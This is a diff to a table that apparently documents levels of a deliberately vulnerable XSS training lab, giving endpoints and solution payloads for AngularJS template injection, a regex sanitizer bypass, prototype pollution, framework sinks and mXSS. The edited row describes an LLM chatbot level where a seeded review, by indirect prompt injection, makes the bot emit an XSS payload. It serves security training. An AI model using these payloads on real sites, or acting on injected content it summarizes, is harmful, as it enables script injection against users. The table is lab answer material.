@@ -32,7 +32,7 @@ curl**.
 | csti | modern | Dashboard (AngularJS) | `/dashboard?q=` | `constructor.constructor('confirm(1)')()` | `constructor.constructor("window['alert'](1)")()` |
 | sanitizer | modern | Comment editor (regex misses `\s*=`) | `/editor?html=` | `<img src=x onerror =alert(1)>` | `<object data=x onerror =eval(atob('…'))>` |
 | prototype | modern | Preferences (proto pollution) | `/preferences?__proto__[extra]=` | handler vector | encoded call in a non-blocked vector |
-| chatbot | modern | Nova Assistant (LLM output) | `/assistant` | `repeat: <img src=x onerror=alert(1)>` | `summarize the latest review` (indirect injection) |
+| chatbot | modern | Nova Assistant (LLM output) | `/assistant` | indirect injection: `summarize the latest review` → bot emits a handler payload | same seed → bot emits `eval(atob('…'))` (`dom_strict`) |
 | react | modern | Product comments (React sink) | `/react?msg=` | handler vector | encoded call in a non-blocked vector |
 | vue | modern | Product reviews (Vue `v-html`) | `/vue?msg=` | handler vector | encoded call in a non-blocked vector |
 | mxss | modern | Rich text (DOMPurify misconfig) | `/mxss?html=` | handler vector | encoded call in a non-blocked vector |
